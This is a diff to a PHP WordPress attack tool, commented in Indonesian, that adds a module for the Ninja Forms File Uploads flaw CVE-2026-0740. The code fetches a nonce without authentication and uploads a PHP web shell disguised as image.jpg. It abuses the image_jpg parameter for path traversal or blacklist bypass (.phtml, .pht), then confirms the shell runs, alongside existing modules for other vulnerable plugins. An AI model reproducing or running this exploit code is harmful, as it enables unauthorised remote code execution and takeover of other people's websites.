@@ -14,7 +14,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.2.0');
+define('BBHX_VERSION', '2.3.0');
 
 $G = [
     'color' => true,
@@ -236,6 +236,7 @@ function probe_plugin_files($slug) {
         'pro-elements'       => ['pro-elements.php'],   // PRO Elements: readme.txt kosong, versi dari header file utama
         'elementor-pro'      => ['elementor-pro.php'],  // Elementor Pro
         'forminator'         => ['forminator.php'],
+        'ninja-forms-uploads' => ['file-uploads.php'],
     ];
     return $map[$slug] ?? [];
 }
@@ -442,6 +443,7 @@ function vuln_db() {
             ['slug' => 'pro-elements',     'max' => '4.2.1',  'title' => 'Elementor Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
             ['slug' => 'elementor-pro',    'max' => '4.2.1',  'title' => 'Elementor Pro Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
             ['slug' => 'forminator',       'max' => '1.56.1', 'title' => 'Forminator custom form: forged Select record -> upload .php unauth',                    'cve' => 'CVE-2026-15748', 'type' => 'Upload -> RCE'],
+            ['slug' => 'ninja-forms-uploads', 'max' => '3.3.26', 'title' => 'Ninja Forms File Uploads: POST temp-name (image_jpg) dipakai mentah -> traversal/ekstensi bypass unauth', 'cve' => 'CVE-2026-0740', 'type' => 'Upload -> RCE'],
         ],
     ];
 }
@@ -1555,6 +1557,111 @@ function try_forminator(Http $h, $shellName, $knownPatched = false) {
     return null;
 }
 
+// ------------------------------------------------------------------ Ninja Forms File Uploads (CVE-2026-0740)
+/** nonce dari respons nf_fu_get_new_nonce; '' kalau gagal (mis. patched >= 3.3.27 balas success:false) */
+function nfu_parse_nonce($body) {
+    $j = json_decode((string) preg_replace('/^\xEF\xBB\xBF/', '', (string) $body), true);
+    if (!is_array($j) || empty($j['success']) || !isset($j['data']) || !is_array($j['data'])) return '';
+    $n = $j['data']['nonce'] ?? '';
+    return (is_string($n) && preg_match('/^[A-Za-z0-9_-]{4,}$/', $n)) ? $n : '';
+}
+
+/** daftar vektor upload NFU (param image_jpg -> URL hasil) sesuai versi; <= 3.3.26 */
+function nfu_vectors($version, $baseName) {
+    $tmp = '/wp-content/uploads/ninja-forms/tmp/';
+    $v = [];
+    if ($version === null || version_compare($version, '3.3.24', '<=')) {
+        // <= 3.3.24: param temp-name (image_jpg) dipakai mentah utk move_uploaded_file -> ../../../ = wp-content/
+        $v[] = ['dest' => '../../../' . $baseName . '.php', 'url' => '/wp-content/' . $baseName . '.php', 'label' => 'traversal .php -> wp-content/'];
+        $v[] = ['dest' => $baseName . '.php', 'url' => $tmp . $baseName . '.php', 'label' => 'tmp .php'];
+    }
+    if ($version === null || version_compare($version, '3.3.25', '==')) {
+        // 3.3.25: traversal di-sanitize, blacklist cuma 7 ekstensi -> .phtml lolos di tmp
+        $v[] = ['dest' => $baseName . '.phtml', 'url' => $tmp . $baseName . '.phtml', 'label' => '.phtml di tmp (3.3.25)'];
+    }
+    if ($version === null || (version_compare($version, '3.3.24', '>') && version_compare($version, '3.3.26', '<='))) {
+        // 3.3.25/3.3.26: blacklist belum mencakup .pht (butuh server map .pht ke PHP)
+        $v[] = ['dest' => $baseName . '.pht', 'url' => $tmp . $baseName . '.pht', 'label' => '.pht di tmp (3.3.26)'];
+    }
+    return $v;
+}
+
+/**
+ * Modul unauth Ninja Forms File Uploads <= 3.3.26 (CVE-2026-0740).
+ * Nonce diminta utk field_id random (tanpa form/field asli); upload file bernama image.jpg (lolos cek ekstensi),
+ * tapi parameter POST image_jpg bikin file ditulis ke nama tujuan pilihan kita (traversal .php / .pht).
+ */
+function try_ninjaforms(Http $h, $shellName, $knownPatched = false, $version = null) {
+    if ($knownPatched) {
+        warn('ninja-forms-uploads v' . $version . ' terdeteksi -> sudah ditambal utk CVE-2026-0740 (butuh <= 3.3.26; >= 3.3.27 pakai whitelist nama tujuan)');
+        return null;
+    }
+    $baseName = preg_replace('/[^A-Za-z0-9]/', '', (string) pathinfo($shellName, PATHINFO_FILENAME));
+    if ($baseName === '') $baseName = 'bbhx';
+    $payload = local_shell_file();
+    $ajax = $h->u('/wp-admin/admin-ajax.php');
+
+    // 1) nonce utk field_id random 16 digit (1-9); di <= 3.3.26 gak ada cek field/form
+    $fid = '';
+    for ($i = 0; $i < 16; $i++) $fid .= (string) random_int(1, 9);
+    $r = $h->request($ajax, http_build_query(['action' => 'nf_fu_get_new_nonce', 'field_id' => $fid]), null, ['Content-Type: application/x-www-form-urlencoded']);
+    $nonce = nfu_parse_nonce($r['body']);
+    if ($nonce === '') {
+        $trim = trim((string) $r['body']);
+        if ($trim === '0' || $trim === '') warn('ninja-forms-uploads: endpoint nf_fu_get_new_nonce gak jawab (plugin kemungkinan tidak aktif)');
+        else warn('ninja-forms-uploads: gagal dapetin nonce (kemungkinan versi patched >= 3.3.27 atau diblok): ' . substr(preg_replace('/\s+/', ' ', strip_tags($trim)), 0, 140));
+        return null;
+    }
+    dbg('ninja-forms-uploads: nonce=' . $nonce . ' field_id=' . $fid);
+
+    $vectors = nfu_vectors($version, $baseName);
+    $blockedMsg = '';
+    foreach ($vectors as $vec) {
+        info('coba ninja-forms-uploads [' . $vec['label'] . '] -> ' . $vec['dest']);
+        $post = [
+            'action'   => 'nf_fu_upload',
+            'nonce'    => $nonce,
+            'form_id'  => $fid,
+            'field_id' => $fid,
+            'image_jpg' => $vec['dest'],
+            'files-' . $fid => new CURLFile($payload, 'image/jpeg', 'image.jpg'),
+        ];
+        $resp = $h->request($ajax, $post);
+        $j = json_decode((string) $resp['body'], true);
+        $errs = is_array($j) ? ($j['errors'] ?? []) : [];
+        $files = (is_array($j) && isset($j['data']['files']) && is_array($j['data']['files'])) ? $j['data']['files'] : [];
+        $tmpName = isset($files[0]['tmp_name']) ? (string) $files[0]['tmp_name'] : '';
+        if ($errs) {
+            $msg = implode('; ', array_map('strval', (array) $errs));
+            if ($blockedMsg === '') $blockedMsg = $msg;
+            dim('ditolak: ' . substr($msg, 0, 160));
+            continue;
+        }
+        if ($tmpName === '') {
+            dim('respons tanpa file: ' . substr(preg_replace('/\s+/', ' ', strip_tags((string) $resp['body'])), 0, 140));
+            continue;
+        }
+        $url = $h->u($vec['url']);
+        if (verify_shell($h, $url)) {
+            ok('ninja-forms-uploads: file mendarat di ' . $vec['url'] . ' & eksekusi PHP OK');
+            return $url;
+        }
+        // file mungkin ada tapi tidak dieksekusi sbg PHP (.pht/.phtml gak dipetakan ke PHP handler, atau uploads deny)
+        $chk = $h->request($url);
+        if ($chk['code'] === 200 && (has($chk['body'], '<?php') || has($chk['body'], '$_GET'))) {
+            warn('ninja-forms-uploads: file ke-upload di ' . $vec['url'] . ' (HTTP 200) tapi TIDAK dieksekusi sbg PHP di server ini');
+            $ext = pathinfo($vec['url'], PATHINFO_EXTENSION);
+            if (in_array($ext, ['pht', 'phtml'], true)) dim('server ini gak map .' . $ext . ' ke PHP handler; andalkan server yg punya AddType .' . $ext . ' atau target versi <= 3.3.24 (traversal .php)');
+            return null;
+        }
+        warn('ninja-forms-uploads: upload dilaporkan sukses (tmp_name=' . $tmpName . ') tapi file gak bisa diakses/dieksekusi di ' . $vec['url'] . ' (HTTP ' . $chk['code'] . ')');
+        return null;
+    }
+    if ($blockedMsg !== '') warn('ninja-forms-uploads: semua vektor ditolak: ' . substr($blockedMsg, 0, 180));
+    else warn('ninja-forms-uploads: exploit gagal');
+    return null;
+}
+
 // ------------------------------------------------------------------ strategi 2..5: butuh kredensial
 function try_rest_media(Http $h, $shellName) {
     $nonce = get_rest_nonce($h);
@@ -1787,6 +1894,12 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
              return try_forminator($h, $shellName, $v !== null && version_compare($v, '1.56.1', '>'));
          },
          'hint' => 'butuh halaman form custom Forminator punya field Upload + Select (versi <= 1.56.1)'],
+        ['slug' => 'ninja-forms-uploads', 'type' => 'ninja-forms-uploads (CVE-2026-0740 temp-name traversal)',
+         'fn' => function () use ($h, $shellName, $recon) {
+             $v = $recon['plugins']['ninja-forms-uploads']['version'] ?? null;
+             return try_ninjaforms($h, $shellName, $v !== null && version_compare($v, '3.3.26', '>'), $v);
+         },
+         'hint' => 'butuh Ninja Forms + File Uploads aktif (versi <= 3.3.26)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
@@ -2015,7 +2128,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -2134,6 +2247,7 @@ function cmd_selftest() {
         'pro-elements'     => ['version' => '4.2.1'],
         'elementor-pro'    => ['version' => '4.2.1'],
         'forminator'       => ['version' => '1.56.1'],
+        'ninja-forms-uploads' => ['version' => '3.3.26'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
@@ -2201,6 +2315,26 @@ function cmd_selftest() {
         && !isset($fmp[0]['values']['input_3']);
     $okFm ? ok('forminator_parse_forms OK (carrier select-1, required keisi, honeypot di-skip)')
           : bad('forminator_parse_forms: ' . json_encode($fmp));
+    // 10c) ninja-forms-uploads: matching versi + parser nonce + vektor per versi
+    $nfuHits = array_column(vuln_hits(['ninja-forms-uploads' => ['version' => '3.3.26']], null), 'slug');
+    $nfuSafe = vuln_hits(['ninja-forms-uploads' => ['version' => '3.3.27']], null);
+    $nfuSafe2 = vuln_hits(['ninja-forms-uploads' => ['version' => '3.3.37']], null);
+    (in_array('ninja-forms-uploads', $nfuHits) && empty($nfuSafe) && empty($nfuSafe2))
+        ? ok('vuln: ninja-forms-uploads 3.3.26 kena, 3.3.27/3.3.37 tidak (patched)')
+        : bad('vuln: ninja-forms-uploads matching versi salah');
+    $v24 = nfu_vectors('3.3.24', 'bbhx');
+    $v25 = nfu_vectors('3.3.25', 'bbhx');
+    $v26 = nfu_vectors('3.3.26', 'bbhx');
+    $v27 = nfu_vectors('3.3.27', 'bbhx');
+    $okNfu = nfu_parse_nonce('{"success":true,"data":{"nonce":"9d66dd4ba0","nonce_expiry":1798690074}}') === '9d66dd4ba0'
+        && nfu_parse_nonce('{"success":false,"data":[]}') === ''
+        && nfu_parse_nonce('0') === ''
+        && count($v24) === 2 && ($v24[0]['dest'] ?? '') === '../../../bbhx.php' && ($v24[0]['url'] ?? '') === '/wp-content/bbhx.php'
+        && count($v25) === 2 && ($v25[0]['dest'] ?? '') === 'bbhx.phtml'
+        && count($v26) === 1 && ($v26[0]['dest'] ?? '') === 'bbhx.pht' && has($v26[0]['url'], '/ninja-forms/tmp/bbhx.pht')
+        && empty($v27);
+    $okNfu ? ok('nfu_parse_nonce + nfu_vectors OK (3.3.24 traversal .php, 3.3.25 .phtml, 3.3.26 .pht, 3.3.27 kosong)')
+           : bad('nfu helpers: nonce/vectors salah ' . json_encode([$v24, $v25, $v26, $v27]));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
